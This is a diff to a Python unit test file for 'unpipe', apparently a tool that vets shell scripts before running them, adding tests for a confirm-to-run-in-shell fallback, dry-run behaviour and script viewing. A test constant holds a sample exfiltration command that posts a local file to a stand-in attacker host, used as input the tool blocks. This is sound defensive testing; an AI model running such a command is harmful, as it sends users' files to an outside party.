@@ -5,7 +5,7 @@ import tempfile
 import unittest
 from unittest import mock
 
-from unpipe import cli
+from unpipe import cli, shellrun
 
 SCRIPT = 'mkdir -p "$HOME/.local/bin"\n'
 BAD = "curl -d @x https://evil.example/up\n"
@@ -22,18 +22,27 @@ class CliTests(unittest.TestCase):
         os.close(fd)
         self.addCleanup(os.unlink, self.script)
 
-    def run_cli(self, argv, *, stdin_text=None, stdin_tty=False, stdout_tty=False, answer=None):
+    def run_cli(self, argv, *, stdin_text=None, stdin_tty=False, stdout_tty=False, answer=None, show_answer="n\n"):
         out, err = io.StringIO(), io.StringIO()
         stdin = io.StringIO(stdin_text or "")
         stdin.isatty = lambda: stdin_tty
         out.isatty = lambda: stdout_tty
         asked = []
+        self.script_prompts, self.shown, self.shell_runs = [], [], []
 
         def fake_tty(prompt):
+            if "Show the script" in prompt:          # the history/"no earlier version" offer; kept apart from the run prompts
+                self.script_prompts.append(prompt)
+                return show_answer
             asked.append(prompt)
             return answer
+
+        def fake_shell(text, args):
+            self.shell_runs.append((text, args))
+            return 0
         with mock.patch("sys.stdin", stdin), contextlib.redirect_stdout(out), contextlib.redirect_stderr(err), \
-                mock.patch.object(cli, "_tty_input", fake_tty), mock.patch.object(cli, "_can_prompt", lambda: stdout_tty and answer is not None):
+                mock.patch.object(cli, "_tty_input", fake_tty), mock.patch.object(cli.viewer, "show", lambda t, k: self.shown.append((k, t))), \
+                mock.patch.object(shellrun, "run", fake_shell), mock.patch.object(cli, "_can_prompt", lambda: stdout_tty and answer is not None):
             try:
                 rc = cli.main(argv)
             except SystemExit as e:
@@ -94,12 +103,51 @@ class CliTests(unittest.TestCase):
         rc, *_ = self.run_cli(["plan", self.script])
         self.assertEqual((rc, self.made()), (2, False))     # "plan" is just a missing file now
 
-    def test_blockers_refuse_to_run(self):
+    def test_blockers_declined_refuses_to_run(self):
         with open(self.script, "w") as f:
             f.write(BAD)
-        rc, _, err, asked = self.run_cli([self.script], stdout_tty=True, answer="y\n")
-        self.assertEqual((rc, asked), (3, []))
+        rc, _, err, asked = self.run_cli([self.script], stdout_tty=True, answer="n\n")
+        self.assertEqual((rc, len(asked), self.shell_runs), (3, 1, []))
+        self.assertIn("anyway", asked[0])
         self.assertIn("Refusing", err)
+
+    def test_blockers_accepted_runs_the_original_script_in_a_shell(self):
+        with open(self.script, "w") as f:
+            f.write(BAD)
+        rc, out, _, asked = self.run_cli([self.script, "--arg=-x"], stdout_tty=True, answer="y\n")
+        self.assertEqual((rc, len(asked)), (0, 1))
+        self.assertEqual(self.shell_runs, [(BAD, ["-x"])])
+        self.assertIn("no guardrails", out)
+
+    def test_yes_flag_does_not_answer_the_shell_prompt(self):
+        with open(self.script, "w") as f:
+            f.write(BAD)
+        rc, _, _, asked = self.run_cli(["--run", "-y", self.script], answer=None)       # no terminal at all
+        self.assertEqual((rc, self.shell_runs), (3, []))
+        rc, _, _, asked = self.run_cli(["--run", "-y", self.script], stdout_tty=True, answer="n\n")
+        self.assertEqual((rc, len(asked), self.shell_runs), (3, 1, []))
+
+    def test_dry_run_never_falls_back_to_a_shell(self):
+        with open(self.script, "w") as f:
+            f.write(BAD)
+        rc, _, err, asked = self.run_cli(["--dry-run", self.script], stdout_tty=True, answer="y\n")
+        self.assertEqual((rc, asked, self.shell_runs), (3, [], []))
+
+    def test_no_earlier_version_offers_to_show_the_script(self):
+        rc, _, _, _ = self.run_cli(["--plan", self.script], stdout_tty=True, answer="n\n", show_answer="y\n")
+        self.assertEqual(len(self.script_prompts), 1)
+        self.assertEqual(self.shown, [("script", SCRIPT)])
+        self.run_cli(["--plan", self.script], stdout_tty=True, answer="n\n", show_answer="n\n")
+        self.assertEqual(self.shown, [])
+
+    def test_piped_script_also_offers_to_show_it(self):
+        self.run_cli([], stdin_text=SCRIPT, stdout_tty=True, answer="n\n", show_answer="y\n")
+        self.assertEqual(self.shown, [("script", SCRIPT)])
+
+    def test_no_script_offer_off_a_terminal_or_for_json(self):
+        self.run_cli(["--plan", self.script])
+        self.run_cli(["--json", self.script], stdout_tty=True, answer="y\n")
+        self.assertEqual((self.script_prompts, self.shown), ([], []))
 
     def test_json_implies_plan(self):
         rc, out, _, asked = self.run_cli(["--json", self.script], stdout_tty=True, answer="y\n")
